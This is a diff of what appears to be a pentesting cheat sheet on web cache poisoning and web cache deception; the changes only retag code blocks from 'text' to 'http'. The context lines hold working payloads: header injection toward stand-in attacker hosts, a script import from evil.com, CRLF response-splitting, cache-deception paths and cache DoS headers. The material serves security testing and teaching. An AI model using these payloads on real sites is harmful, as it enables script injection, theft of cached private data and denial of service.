@@ -40,43 +40,43 @@ Web cache poisoning stores a response influenced by input that the cache does no
 <summary>Unkeyed Header Inputs</summary>
 
 {% code title="Reverse proxies / CDNs that trust X-Forwarded-Host" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil-attacker.com
 ```
 {% endcode %}
 
 {% code title="XFH reflected unsanitized into HTML body" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil.com"><script>import('//evil.com/x.js')</script>
 ```
 {% endcode %}
 
 {% code title="Akamai / custom origin configs" overflow="wrap" %}
-```text
+```http
 X-Host: evil-attacker.com
 ```
 {% endcode %}
 
 {% code title="Send together with X-Forwarded-Host: evil.com" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Scheme: http
 ```
 {% endcode %}
 
 {% code title="Nginx / many app frameworks" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Proto: http
 ```
 {% endcode %}
 
 {% code title="Apache mod_proxy chains" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Server: evil-attacker.com
 ```
 {% endcode %}
 
 {% code title="IIS, Symfony front controllers" overflow="wrap" %}
-```text
+```http
 X-Original-URL: /admin
 ```
 {% endcode %}
@@ -88,7 +88,7 @@ X-Original-URL: /admin
 <summary>Cache-Key Probing &amp; Discovery</summary>
 
 {% code title="Mandatory safety step" overflow="wrap" %}
-```text
+```http
 GET /?cb=zxcv1 HTTP/1.1
 X-Forwarded-Host: canary123.attacker.com
 ```
@@ -101,7 +101,7 @@ Pragma: no-cache
 {% endcode %}
 
 {% code title="Identifying unkeyed inputs" overflow="wrap" %}
-```text
+```http
 GET / HTTP/1.1
 Host: target.com
 Foo: bar123
@@ -109,7 +109,7 @@ Foo: bar123
 {% endcode %}
 
 {% code title="Unkeyed query params" overflow="wrap" %}
-```text
+```http
 GET /?utm_source=test HTTP/1.1
 ```
 {% endcode %}
@@ -133,31 +133,31 @@ Accept-Encoding: gzip, deflate, br, identity, zs7d9
 <summary>Web Cache Deception</summary>
 
 {% code title="CDN caches by extension; origin ignores suffix" overflow="wrap" %}
-```text
+```http
 GET /account/profile/nonexistent.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="API returns same body for any path suffix" overflow="wrap" %}
-```text
+```http
 GET /api/me/wcd.js HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Cache/origin path-normalization mismatch" overflow="wrap" %}
-```text
+```http
 GET /settings/foo%2e%2e%2fbar.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Delimiter-parsing discrepancy" overflow="wrap" %}
-```text
+```http
 GET /account%00.css HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Extension-based cache rules" overflow="wrap" %}
-```text
+```http
 GET /account.css?x=1 HTTP/1.1
 ```
 {% endcode %}
@@ -169,32 +169,32 @@ GET /account.css?x=1 HTTP/1.1
 <summary>Response-Splitting &amp; Header DoS</summary>
 
 {% code title="Header value reflected into response headers" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil.com%0d%0aSet-Cookie:%20poison=1
 ```
 {% endcode %}
 
 {% code title="Param reflected into Location/header" overflow="wrap" %}
-```text
+```http
 GET /?lang=en%0d%0aContent-Length:%200%0d%0a%0d%0a HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Cache limit &gt; origin limit (HHO variant)" overflow="wrap" %}
-```text
+```http
 X-Metadata-Header: AAAAAAAA...[~8KB of A's]...AAAA
 ```
 {% endcode %}
 
 {% code title="HMC / duplicate-header CPDoS" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: a.com
 X-Forwarded-Host: b.com
 ```
 {% endcode %}
 
 {% code title="Cached 400/403/404 denial" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: target.com\n\rEvil
 ```
 {% endcode %}
@@ -206,25 +206,25 @@ X-Forwarded-Host: target.com\n\rEvil
 <summary>Parameter Cloaking &amp; Internal Cache</summary>
 
 {% code title="Ruby on Rails / parsers that split on ;" overflow="wrap" %}
-```text
+```http
 GET /?keyed=1;excluded_param=cachebuster HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="JSONP / callback reflection" overflow="wrap" %}
-```text
+```http
 GET /?callback=poison;utm_content=x HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="First-vs-last param precedence mismatch" overflow="wrap" %}
-```text
+```http
 GET /?utm_source=x&utm_source=evil HTTP/1.1
 ```
 {% endcode %}
 
 {% code title="Poisoned static asset imported site-wide" overflow="wrap" %}
-```text
+```http
 GET /js/app.js?cb=1 HTTP/1.1
 X-Forwarded-Host: evil.com
 ```
